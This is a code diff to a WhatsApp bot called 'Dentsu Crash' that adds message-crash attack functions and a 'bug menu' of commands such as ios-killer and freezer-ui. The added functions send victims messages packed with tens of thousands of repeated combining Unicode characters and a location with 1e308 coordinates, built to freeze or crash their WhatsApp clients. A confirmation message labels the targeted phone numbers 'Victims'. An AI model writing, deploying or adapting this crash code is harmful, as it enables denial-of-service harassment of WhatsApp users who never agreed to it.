@@ -215,26 +215,126 @@ if (getSetting(m.chat, "autoTyping", true)) {
 if (m.message) {
     console.log(chalk.hex('#3498db')(`message " ${m.message} "  from ${pushname} id ${m.isGroup ? `group ${groupMetadata.subject}` : 'private chat'}`));
 }
-//======≠================BUG FEACTURES==≠==========\\
+
+//===============================================
+
+async function VsxBlankNewlaster(rich, target) {
+  const message = generateWAMessageFromContent(target, proto.Message.fromObject({
+    
+    newsletterAdminInviteMessage: {
+      newsletterJid: "1234567890@newsletter",
+      newsletterName: "ꦾ" + "ꦽ".repeat(30000),
+      jpegThumbnail: Buffer.alloc(10),
+      caption:"ꦾ" + "ꦽ".repeat(30000),
+      inviteExpiration: Math.floor(Date.now() / 1000) + (7 * 24 * 60 * 60),
+
+      inviteMessage: "Hi bro it's me from natsu"
+    },
+
+    contextInfo: {
+      mentionedJid: [
+        "0@s.whatsapp.net"
+      ],
+      forwardingScore: 1,
+      isForwarded: true,
+      businessMessageForwardInfo: {
+        businessOwnerJid: "242068586731@s.whatsapp.net"
+      },
+      externalAdReply: {
+        title: "ꦽ".repeat(30000),
+        body: "ꦾ".repeat(30000),
+        thumbnail: Buffer.alloc(10),
+        mediaType: 1,
+        renderLargerThumbnail: false,
+        showAdAttribution: true,
+      }
+    }
+
+  }), { userJid: rich.user.id })
+
+  await rich.relayMessage(target, message.message, { messageId: message.key.id })
+}
+
+async function VsxC(rich, target) {
+  try {
+    const ViziCrash = "ꦽ".repeat(10000) + "𑇂𑆵𑆴𑆿".repeat(10000) + "𑜦𑜠".repeat(10000);
+    await rich.sendMessage(target, { 
+      location: { 
+        degreesLatitude: 1e308, 
+        degreesLongitude: 1e308,
+        name: "NATSU" + ViziCrash + "\nhttps://wa.me/0000000?text=KOD123",
+        address: "Congo Brazzaville, Indonesia, Malaysia" + ViziCrash
+      } 
+    });
+
+  } catch (error) {
+    console.error("error:", error);
+  }
+      }
+  
+  
+async function doneress () {
+  if (!text) throw "Done Response"
+  let pepec = args[0].replace(/[^0-9]/g, "")
+  let thumbnailUrl = "https://jpcdn.it/img/bf06f4bf11aa20fe8068e0ef1ae68f0e.jpg"
+  let ressdone = `
+╔═━━━━━━━━━◈━━━━━━━━━═╗
+│ ─( P҇r҇o҇c҇e҇s҇s҇ A҇c҇t҇i҇v҇e҇d҇ S҇e҇n҇d ҇🦠 )─
+│
+│⪼ T̶y̶p̶e̶ B̶u̶g̶ : *${command}*
+│⪼ V̶i̶c̶t̶i̶m̶s̶ : *${pepec}*
+╚═━━━━━━━━━◈━━━━━━━━━═╝
+Y̶o̶ R̶i̶s̶q̶u̶e̶ B̶a̶n̶ , P̶a̶u̶s̶e̶ 5 M̶i̶n̶ 🫂
+` 
+  
+  rich.sendMessage(m.chat, {
+    video: {
+      url: 'https://files.catbox.moe/mb7r76.mp4'
+    },
+    caption: ressdone,
+    gifPlayback: true, 
+    contextInfo: {
+      mentionedJid: [m.sender],
+      externalAdReply: {
+        showAdAttribution: false,
+        title: '⃟ ⃟🩸D҇e҇n҇t҇s҇u҇_C҇r҇a҇s҇h҇҇⃝♞',
+        body: '𝒄𝒓𝒂𝒔𝒉 𝒇𝒓𝒐𝒎 𝒄𝒐𝒏𝒈𝒐𝒃 𝒃𝒓𝒐',
+        thumbnailUrl: 'https://jpcdn.it/img/bf06f4bf11aa20fe8068e0ef1ae68f0e.jpg',
+        sourceUrl: 'https://whatsapp.com/channel/0029VbC1s7fFnSz1YhZYc01h',
+        mediaType: 1, 
+        renderLargerThumbnail: false
+      },
+      forwardedNewsletterMessageInfo: {
+        newsletterJid: '120363423640959729@newsletter',
+        newsletterName: '𝒄𝒓𝒂𝒔𝒉 𝒇𝒓𝒐𝒎 𝒄𝒐𝒏𝒈𝒐𝒃 𝒃𝒓𝒐',
+        serverMessageId: -1
+      }
+    },
+    headerType: 4,
+    viewOnce: false
+  }, { quoted: m });
+}
+
+//============================================
+
 
 
 switch(command) {
+case 'bug':
 case 'allmenu':
+case 'bugmenu':
 case 'menu': {
     
- await rich.sendMessage(m.chat, { react: { text: '✅', key: m.key } });
+ await rich.sendMessage(m.chat, { react: { text: '🦠', key: m.key } });
     
     const menuImages = [
        'https://jpcdn.it/img/dcc687389e919648b33afb64dbdcdbbf.jpg',
        'https://jpcdn.it/img/dcc687389e919648b33afb64dbdcdbbf.jpg',
-       'https://jpcdn.it/img/bf06f4bf11aa20fe8068e0ef1ae68f0e.jpg'
+       'https://jpcdn.it/img/dcc687389e919648b33afb64dbdcdbbf.jpg'
        ];
 
-    // Image locale (42 Ko) : le menu part sans attendre le téléchargement distant.
-    const localMenuImage = path.join(__dirname, 'media', 'menu.jpg');
-    const richImageUrl = fs.existsSync(localMenuImage)
-        ? localMenuImage
-        : menuImages[Math.floor(Math.random() * menuImages.length)];
+    // Randomly select an image for the menu
+    const richImageUrl = menuImages[Math.floor(Math.random() * menuImages.length)];
 
     const menuText = `
 > ( 🩸 )  *${m.pushName}*  
@@ -243,12 +343,27 @@ case 'menu': {
   \`▓█ を送信で🔥きは 私は █▓\`
 ╚═━━━━━━━━━◈━━━━━━━━━━═╝
 ┃ Developer : Natsu Tech
-┃ Version : V37.8
-┃ BotName :  dentsu bug - V37.8 
+┃ Version : 3.9.0
+┃ BotName :  ⃟D҇e҇n҇t҇s҇u҇_C҇r҇a҇s҇h҇҇⃝♞ 
 ┃ Status : BotBugFree ¿?
 ┃ Mode : ${rich.public ? 'Public ' : 'Self'}
 ┃ Action : ẉ.dev/NatsuorDentsu
 ◥◣
+╔═━━━━━━━━━◈━━━━━━━━━━═╗
+     \`𖣘 𝘽𝙐𝙂 𝙈𝙀𝙉𝙐 𖣘\`
+╚═━━━━━━━━━◈━━━━━━━━━━═╝
+◥◣
+┃◣◥ ¿ freezer-ui
+┃◣◥ ¿ delayghost
+┃◣◥ ¿ ghost-hard
+┃◣◥ ¿ blank-ish
+┃◣◥ ¿ protocolzero
+┃◣◥ ¿ ios-killer
+┃◣◥ ¿ nightmare
+┃◣◥ ¿ ios-crash
+┃◣◥ ¿ ghostuis
+┃◣◥ ¿ ☺️
+┃◣◥ ¿ 🥲
 ╔═━━━━━━━━━◈━━━━━━━━━━═╗
 \`𖣘 𝙊𝙒𝙉𝙀𝙍 ¿? 𝗚𝗥𝗢𝗨𝗣 𝙈𝙀𝙉𝙐 𖣘\`
 ╚═━━━━━━━━━◈━━━━━━━━━━═╝  
@@ -274,7 +389,7 @@ case 'menu': {
 ┃◣◥ ¿ bot
 ┃◣◥ ¿ connect 
 ╔═━━━━━━━━━◈━━━━━━━━━━═╗
-> dentsu bug V37.8 - Panel Ptérodactyle
+> B҇y҇ N҇a҇t҇s҇u҇ s҇ P҇r҇o҇j҇e҇c҇t҇ b҇u҇g҇ a҇l҇l҇ f҇o҇r҇ y҇o҇u҇
 ╚═━━━━━━━━━◈━━━━━━━━━━═╝
  `;
 
@@ -286,20 +401,15 @@ case 'menu': {
             participant: "0@s.whatsapp.net"
         },
         message: {
-            conversation: "🛒 99999999 articles                       dentsu bug"
+            conversation: "🛒 99999999 articles                       DentsuCrash"
         }
     };
 
-    // Envoi direct : l'image locale évite 1 à 3 s de téléchargement.
-    try {
-        await rich.sendMessage(from, {
-            image: { url: richImageUrl },
-            caption: menuText
-        }, { quoted: fakeSystem });
-    } catch (e) {
-        // Repli : le texte seul, pour que le menu arrive quand même vite.
-        await rich.sendMessage(from, { text: menuText }, { quoted: fakeSystem });
-    }
+    // Send the menu image with the caption
+    await rich.sendMessage(from, {
+        image: { url: richImageUrl },
+        caption: menuText
+    }, { quoted: fakeSystem });
 }
 break;
 
